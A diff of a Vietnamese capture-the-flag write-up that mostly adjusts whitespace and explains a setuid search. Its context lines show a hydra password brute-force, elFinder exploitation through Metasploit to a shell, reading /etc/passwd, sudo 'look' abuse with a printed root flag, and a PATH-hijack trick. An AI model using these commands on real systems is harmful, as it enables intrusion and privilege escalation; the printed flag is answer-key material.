@@ -95,7 +95,7 @@ hydra -l jose -P /usr/share/seclists/Passwords/Common-Credentials/10-million-pas
 
 ![](../../zimage/Pasted%20image%2020250426134902.png)
 
-=> Khai thác **elFinder** bằng Metasploit. 
+=> Khai thác **elFinder** bằng Metasploit.  
 #### **metasploit**
 
 Using **metasploit** to gain shell access
@@ -112,7 +112,6 @@ meterpreter> shell
 
 Sau khi truy cập vào shell
 - User hiện tại: **www-data** 
-
 
  `cat /etc/passwd`
 
@@ -181,7 +180,7 @@ cat: /home/think/user.txt: Permission denied
 
 ### **Privileged Escalation Part 1**
 
-- `find / -perm -4000 2>/dev/null`
+- `find / -perm -4000 2>/dev/null` là một lệnh **trên Linux/Unix** để tìm các file **setuid**, nghĩa là những file khi thực thi sẽ chạy với **quyền của owner**, không phải quyền của user đang chạy.
 
 ```
 find / -perm -4000 2>/dev/null
@@ -335,7 +334,6 @@ think@lookup:~$ sudo look '' "$LFILE"
 -> root.txt: `5a285a9f257e45c68bb6c9f9f57d18e8`
 
 ### **Path Hijack**
-
 - Loại kỹ thuật leo thang bằng cách chỉnh sửa biến môi trường **$PATH**, thực thi lệnh tuân theo thứ tự của biến
 ```
 echo 'echo PWNED' > /tmp/ls
